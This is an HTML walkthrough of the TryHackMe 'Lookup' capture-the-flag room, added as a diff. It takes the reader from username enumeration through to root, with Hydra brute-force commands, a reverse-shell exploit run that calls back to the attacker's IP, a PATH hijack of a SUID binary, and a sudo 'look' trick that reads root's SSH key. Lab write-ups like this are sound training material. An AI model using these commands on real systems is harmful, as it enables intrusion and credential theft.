@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Lookup — TryHackMe CTF Walkthrough</title>
+</head>
+<body>
+
+<h1>Lookup — TryHackMe CTF Walkthrough</h1>
+
+<h2>A Full-Chain Exploitation Journey: From Enumeration to Root</h2>
+
+<p><em>This writeup documents the Lookup room on TryHackMe — a beautifully chained machine that walks you through enumeration, web exploitation, privilege escalation, and lateral movement. Every step builds on the last. No single vulnerability gives you root — you must chain them all.</em></p>
+
+<hr>
+
+<h2>Step 1: Reconnaissance &amp; Network Scanning</h2>
+
+<p>The journey begins with a simple ping to confirm the target is alive. Once we verify connectivity, an Nmap scan maps the attack surface.</p>
+
+<pre><code>nmap -p- -T4 &lt;TARGET_IP&gt; -oN nmap/lookup</code></pre>
+
+<p>The scan reveals two open ports:</p>
+
+<ul>
+<li><strong>Port 22</strong> — SSH</li>
+<li><strong>Port 80</strong> — HTTP</li>
+</ul>
+
+<figure>
+<img src="PLACEHOLDER_nmap_scan.png" alt="Nmap scan results showing open ports" />
+<figcaption>📸 Nmap scan results showing open ports</figcaption>
+</figure>
+
+<hr>
+
+<h2>Step 2: Web Enumeration</h2>
+
+<p>Browsing to the target IP immediately redirects to <code>lookup.thm</code>. Since this domain isn't publicly registered, we resolve it locally by adding it to <code>/etc/hosts</code>:</p>
+
+<pre><code>echo "&lt;TARGET_IP&gt;    lookup.thm" &gt;&gt; /etc/hosts</code></pre>
+
+<p>Refreshing the browser reveals a <strong>login page</strong>. Source code inspection yields nothing useful. Testing credentials reveals something interesting:</p>
+
+<ul>
+<li>Entering <code>admin:admin</code> → <em>"Wrong password. Please try again."</em></li>
+<li>Entering a random username → <em>"Wrong username or password."</em></li>
+</ul>
+
+<p>This <strong>difference in error messages</strong> is a critical clue — the system is leaking that the username <code>admin</code> actually exists.</p>
+
+<figure>
+<img src="PLACEHOLDER_login_page.png" alt="Login page at lookup.thm" />
+<figcaption>📸 Login page at lookup.thm</figcaption>
+</figure>
+
+<figure>
+<img src="PLACEHOLDER_error_difference.png" alt="Error message difference between valid and invalid usernames" />
+<figcaption>📸 Error message difference revealing username enumeration</figcaption>
+</figure>
+
+<blockquote>
+<p><strong>Key takeaway:</strong> Always test login forms for different error messages. A form that says "wrong password" vs "wrong username" is unintentionally confirming which part of your credentials is correct.</p>
+</blockquote>
+
+<hr>
+
+<h2>Step 3: Username Enumeration &amp; Password Brute Force</h2>
+
+<p>With confirmed username-based error behavior, we use <strong>Hydra</strong> to enumerate valid usernames from a large wordlist:</p>
+
+<pre><code>hydra -L userlist.txt -p admin lookup.thm http-post-form \
+"/login.php:username=^USER^&amp;password=^PASS^:Wrong username"</code></pre>
+
+<p>Two valid usernames surface: <code>admin</code> and a second account. The admin password proves too complex to crack in reasonable time — but the second user is a different story. We brute-force their password:</p>
+
+<pre><code>hydra -l &lt;USER&gt; -P /path/to/wordlist.txt lookup.thm http-post-form \
+"/login.php:username=^USER^&amp;password=^PASS^:Wrong password"</code></pre>
+
+<figure>
+<img src="PLACEHOLDER_hydra_username.png" alt="Hydra running username enumeration" />
+<figcaption>📸 Hydra running username enumeration</figcaption>
+</figure>
+
+<figure>
+<img src="PLACEHOLDER_hydra_password.png" alt="Hydra finding the valid password" />
+<figcaption>📸 Hydra successfully cracking the second user's password</figcaption>
+</figure>
+
+<hr>
+
+<h2>Step 4: Logging In &amp; Discovering the File Manager</h2>
+
+<p>Logging in with the discovered credentials drops us into a web application called <strong>Finder</strong> — a browser-based file manager. Most files are locked behind permissions, but navigating to <strong>Settings → About</strong> reveals something valuable: the <strong>exact version number</strong> of the application.</p>
+
+<figure>
+<img src="PLACEHOLDER_finder_dashboard.png" alt="Finder web file manager dashboard" />
+<figcaption>📸 The Finder web file manager dashboard</figcaption>
+</figure>
+
+<figure>
+<img src="PLACEHOLDER_finder_version.png" alt="Finder version number disclosed in About page" />
+<figcaption>📸 Version number disclosed in the About page</figcaption>
+</figure>
+
+<blockquote>
+<p><strong>Key takeaway:</strong> Always check application version disclosure. A version number is a direct line to known CVEs and public exploits.</p>
+</blockquote>
+
+<hr>
+
+<h2>Step 5: Exploiting the File Manager (Remote Code Execution)</h2>
+
+<p>Searching for public exploits against this Finder version leads straight to a <strong>GitHub repository</strong> with a working Python 3 exploit script. We set up a Netcat listener and fire it off:</p>
+
+<pre><code>nc -lvnp 4444</code></pre>
+
+<pre><code>python3 exploit.py -t http://files.lookup.thm -lh &lt;YOUR_IP&gt; -lp 4444</code></pre>
+
+<p>Within seconds — a reverse shell lands.</p>
+
+<figure>
+<img src="PLACEHOLDER_reverse_shell.png" alt="Reverse shell received as www-data" />
+<figcaption>📸 Reverse shell received as www-data</figcaption>
+</figure>
+
+<p>We're in as <code>www-data</code> — a low-privilege web server user. The real work begins now.</p>
+
+<hr>
+
+<h2>Step 6: Local Enumeration &amp; PATH Hijacking</h2>
+
+<p>A search for SUID binaries turns up something unusual — a binary called <code>pwm</code>:</p>
+
+<pre><code>find / -type f -perm -4000 2>/dev/null</code></pre>
+
+<p>Running <code>pwm</code> reveals its behavior: it calls the <code>id</code> command internally, then attempts to read a <code>.passwords</code> file from the home directory of whichever user <code>id</code> returns. This is the attack vector.</p>
+
+<p><strong>The plan:</strong> hijack the <code>PATH</code> environment variable to intercept the <code>id</code> call and make it return a different user — <code>think</code>.</p>
+
+<pre><code>echo 'echo "uid=1000(think) gid=1000(think) groups=1000(think)"' &gt; /tmp/id
+chmod +x /tmp/id
+export PATH=/tmp:$PATH</code></pre>
+
+<p>Now when <code>pwm</code> calls <code>id</code>, it runs our fake binary instead — and reads <code>think</code>'s password file.</p>
+
+<figure>
+<img src="PLACEHOLDER_suid_list.png" alt="SUID binary list including pwm" />
+<figcaption>📸 SUID binary list including the unusual pwm binary</figcaption>
+</figure>
+
+<figure>
+<img src="PLACEHOLDER_path_hijack.png" alt="pwm leaking think's passwords via PATH hijack" />
+<figcaption>📸 pwm outputs think's password list after PATH hijacking</figcaption>
+</figure>
+
+<blockquote>
+<p><strong>Key takeaway:</strong> PATH hijacking is a powerful technique against SUID binaries that call other programs by name (not full path). Always check what commands a SUID binary executes.</p>
+</blockquote>
+
+<hr>
+
+<h2>Step 7: Horizontal Privilege Escalation — SSH as <code>think</code></h2>
+
+<p>We now have a list of potential passwords for <code>think</code>. We save them to a file and run Hydra against SSH:</p>
+
+<pre><code>hydra -l think -P passwords.txt ssh://lookup.thm</code></pre>
+
+<p>A valid password is found. We log in:</p>
+
+<pre><code>ssh think@lookup.thm</code></pre>
+
+<p>This is called <strong>horizontal privilege escalation</strong> — we didn't jump straight to root, but moved laterally to a more capable user account.</p>
+
+<figure>
+<img src="PLACEHOLDER_ssh_think.png" alt="Hydra cracking SSH password for think" />
+<figcaption>📸 Hydra finding the correct SSH password for think</figcaption>
+</figure>
+
+<figure>
+<img src="PLACEHOLDER_user_flag.png" alt="User flag captured in think's home directory" />
+<figcaption>📸 User flag captured!</figcaption>
+</figure>
+
+<hr>
+
+<h2>Step 8: Vertical Privilege Escalation — Root via <code>look</code> + SSH Key</h2>
+
+<p>Checking what sudo permissions <code>think</code> has:</p>
+
+<pre><code>sudo -l</code></pre>
+
+<p>The user <code>think</code> can run <code>/usr/bin/look</code> as root — <strong>without a password</strong>. A quick check on <a href="https://gtfobins.github.io">GTFOBins</a> confirms this binary can be abused to read arbitrary files:</p>
+
+<pre><code>LFILE=/root/.ssh/id_rsa
+sudo look '' "$LFILE"</code></pre>
+
+<p>Root's private SSH key is printed to the screen. We copy it, fix its permissions locally, and log in as root:</p>
+
+<pre><code>chmod 600 root_id_rsa
+ssh -i root_id_rsa root@lookup.thm</code></pre>
+
+<figure>
+<img src="PLACEHOLDER_root_key.png" alt="Root's private SSH key extracted via look" />
+<figcaption>📸 Root's private SSH key extracted using look</figcaption>
+</figure>
+
+<figure>
+<img src="PLACEHOLDER_root_shell.png" alt="Logged in as root" />
+<figcaption>📸 We are root!</figcaption>
+</figure>
+
+<p>The root flag is ours.</p>
+
+<hr>
+
+<h2>Full Attack Chain Summary</h2>
+
+<figure>
+
+<table>
+<thead>
+<tr><th>Stage</th><th>Technique</th></tr>
+</thead>
+<tbody>
+<tr><td>Web Recon</td><td>Error-based username enumeration</td></tr>
+<tr><td>Initial Access</td><td>Password brute-force + RCE via file manager exploit</td></tr>
+<tr><td>Foothold</td><td>Reverse shell as www-data</td></tr>
+<tr><td>Lateral Movement</td><td>PATH variable hijacking with SUID binary (pwm)</td></tr>
+<tr><td>Horizontal Privesc</td><td>SSH brute-force with leaked passwords</td></tr>
+<tr><td>Vertical Privesc</td><td>GTFOBins look → read root's SSH private key</td></tr>
+<tr><td>Root</td><td>SSH login with stolen private key</td></tr>
+</tbody>
+</table>
+
+</figure>
+
+<hr>
+
+<h2>Final Thoughts</h2>
+
+<p>The Lookup room is a masterclass in <strong>chained exploitation</strong>. What makes it special is that no single step alone gets you to root — you must combine web exploitation, binary abuse, environment variable manipulation, and misconfigurations in sequence.</p>
+
+<p>If you're looking to sharpen your CTF skills, this room is an excellent exercise in thinking like an attacker: observe everything, assume nothing is intentional, and always ask <em>"what happens if I change this?"</em></p>
+
+<p>Happy hacking — and see you in the next room. 🔐</p>
+
+</body>
+</html>
